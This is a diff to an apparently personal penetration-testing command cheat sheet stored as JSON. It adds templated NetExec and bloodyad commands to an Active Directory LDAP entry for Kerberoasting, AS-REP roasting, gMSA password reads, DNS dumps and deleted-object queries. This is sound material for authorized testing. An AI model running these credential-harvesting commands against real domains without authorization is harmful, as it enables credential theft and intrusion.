@@ -236,7 +236,7 @@
         "section": "active-directory",
         "title": "LDAP Enumeration - TCP 389",
         "description": "Initial Enumeration",
-        "command": "# Anonymous bind\nldapsearch -x -H ldap://{{ip}} -b '{{base_dn}}'\n\n# Authenticated\nldapsearch -x -H ldap://{{ip}} -D '{{ldap_bind}}' -w '{{password}}' -b '{{base_dn}}'\n\n# Find users\nldapsearch -x -H ldap://{{ip}} -D '{{ldap_bind}}' -w '{{password}}' -b '{{base_dn}}' \"(objectClass=user)\" sAMAccountName\n\n# Find computers\nldapsearch -x -H ldap://{{ip}} -D '{{ldap_bind}}' -w '{{password}}' -b '{{base_dn}}' \"(objectClass=computer)\" name\n\n# NetExec LDAP\nnxc ldap {{ip}} -u '{{username}}' -p '{{password}}' -d '{{domain}}' --users\nnxc ldap {{ip}} -u '{{username}}' -p '{{password}}' -d '{{domain}}' --groups"
+        "command": "# Anonymous bind\nldapsearch -x -H ldap://{{ip}} -b '{{base_dn}}'\n\n# Authenticated\nldapsearch -x -H ldap://{{ip}} -D '{{ldap_bind}}' -w '{{password}}' -b '{{base_dn}}'\n\n# Find users\nldapsearch -x -H ldap://{{ip}} -D '{{ldap_bind}}' -w '{{password}}' -b '{{base_dn}}' \"(objectClass=user)\" sAMAccountName\n\n# Find computers\nldapsearch -x -H ldap://{{ip}} -D '{{ldap_bind}}' -w '{{password}}' -b '{{base_dn}}' \"(objectClass=computer)\" name\n\n# NetExec LDAP\nnxc ldap {{ip}} -u '{{username}}' -p '{{password}}' -d '{{domain}}' --users\nnxc ldap {{ip}} -u '{{username}}' -p '{{password}}' -d '{{domain}}' --groups\n\n# Kerberoasting\nnxc ldap {{ip}} -d {{domain}} -u '{{username}}' -p '{{password}}' --kerberoast {{output_file}}\n\n# AS-REP Roasting\nnxc ldap {{ip}} -d {{domain}} -u '{{username}}' -p '{{password}}' --asreproast\n\n# ms-DS-MachineAccountQuota\nnxc ldap {{ip}} -d {{domain}} -u '{{username}}' -p '{{password}}' -M maq\n\n# gMSA\nnxc ldap {{ip}} -d {{domain}} -u '{{username}}' -p '{{password}}' --gmsa\n\n# DNS dump\nbloodyad --host {{dc_ip}} -d {{domain}} -u {{username}} -p '{{password}}' get dnsDump --zone {{domain}}\n\n# Deleted Objects (check for each compromised user)\nnxc ldap {{ip}} -d {{domain}} -u {{username}} -p '{{password}}' -M tombstone -o ACTION=query"
       },
       {
         "id": "custom-1793557191160-ezgi3k",
@@ -793,5 +793,5 @@
       }
     ]
   },
-  "exportedAt": "2026-12-05T19:37:17.641Z"
+  "exportedAt": "2026-12-07T15:03:28.320Z"
 }
